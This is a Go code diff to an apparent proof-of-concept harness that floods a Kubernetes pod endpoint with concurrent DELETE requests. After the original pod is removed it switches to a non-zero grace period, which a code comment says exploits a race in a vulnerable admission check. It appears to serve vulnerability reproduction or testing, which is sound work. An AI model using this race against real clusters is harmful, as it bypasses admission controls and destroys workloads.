@@ -22,6 +22,10 @@ type statusResponse struct {
 	Details struct {
 		UID string `json:"uid"`
 	} `json:"details"`
+	Metadata struct {
+		UID               string `json:"uid"`
+		DeletionTimestamp string `json:"deletionTimestamp"`
+	} `json:"metadata"`
 }
 
 type deleteOptions struct {
@@ -69,7 +73,9 @@ func main() {
 		IdleConnTimeout:     10 * time.Second,
 	}
 	client := &http.Client{Transport: transport, Timeout: 3 * time.Second}
-	body, _ := json.Marshal(deleteOptions{APIVersion: "v1", Kind: "DeleteOptions", GracePeriodSeconds: 0})
+	bodyImmediate, _ := json.Marshal(deleteOptions{APIVersion: "v1", Kind: "DeleteOptions", GracePeriodSeconds: 0})
+	bodyGraceful, _ := json.Marshal(deleteOptions{APIVersion: "v1", Kind: "DeleteOptions", GracePeriodSeconds: 30})
+	var useGraceful atomic.Bool
 	url := fmt.Sprintf("%s/api/v1/namespaces/%s/pods/%s", server, namespace, podName)
 	deadline := time.Now().Add(time.Duration(durationSeconds) * time.Second)
 
@@ -82,6 +88,10 @@ func main() {
 		go func() {
 			defer wg.Done()
 			for time.Now().Before(deadline) {
+				body := bodyImmediate
+				if useGraceful.Load() {
+					body = bodyGraceful
+				}
 				req, err := http.NewRequest(http.MethodDelete, url, bytes.NewReader(body))
 				if err != nil {
 					countErrors.Add(1)
@@ -101,13 +111,24 @@ func main() {
 					count200.Add(1)
 					var result statusResponse
 					_ = json.Unmarshal(raw, &result)
+					uid := result.Details.UID
+					if uid == "" {
+						uid = result.Metadata.UID
+					}
+					if uid == oldUID {
+						// Delete the original Pod immediately, then use a non-zero
+						// grace period for the replacement. This makes the vulnerable
+						// admission check a single storage update rather than the
+						// two-stage zero-grace delete path.
+						useGraceful.Store(true)
+					}
 					outputMu.Lock()
 					f, openErr := os.OpenFile(os.Getenv("RESULTS_FILE"), os.O_CREATE|os.O_APPEND|os.O_WRONLY, 0600)
 					if openErr == nil {
-						_, _ = fmt.Fprintf(f, "%s,%d,%s,%s\n", time.Now().Format(time.RFC3339Nano), resp.StatusCode, result.Details.UID, result.Message)
+						_, _ = fmt.Fprintf(f, "%s,%d,%s,%s\n", time.Now().Format(time.RFC3339Nano), resp.StatusCode, uid, result.Metadata.DeletionTimestamp)
 						_ = f.Close()
 					}
-					if result.Details.UID == oldUID {
+					if uid == oldUID {
 						_ = os.WriteFile(os.Getenv("OLD_DELETED_MARKER"), []byte("old Pod deletion observed\n"), 0600)
 					}
 					outputMu.Unlock()
